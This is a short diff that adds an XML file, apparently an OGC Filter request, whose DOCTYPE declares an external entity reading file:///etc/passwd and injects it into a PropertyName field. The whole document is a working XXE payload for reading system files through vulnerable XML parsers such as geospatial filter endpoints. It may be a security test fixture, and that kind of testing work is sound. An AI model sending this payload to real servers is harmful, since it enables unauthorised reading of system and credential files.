@@ -1,0 +1,9 @@
+<!DOCTYPE root [
+  <!ENTITY xxe SYSTEM "file:///etc/passwd">
+]>
+<ogc:Filter xmlns:ogc="http://opengis.net">
+  <ogc:PropertyIsEqualTo>
+    <ogc:PropertyName>&xxe;</ogc:PropertyName>
+    <ogc:Literal>1</ogc:Literal>
+  </ogc:PropertyIsEqualTo>
+</ogc:Filter>
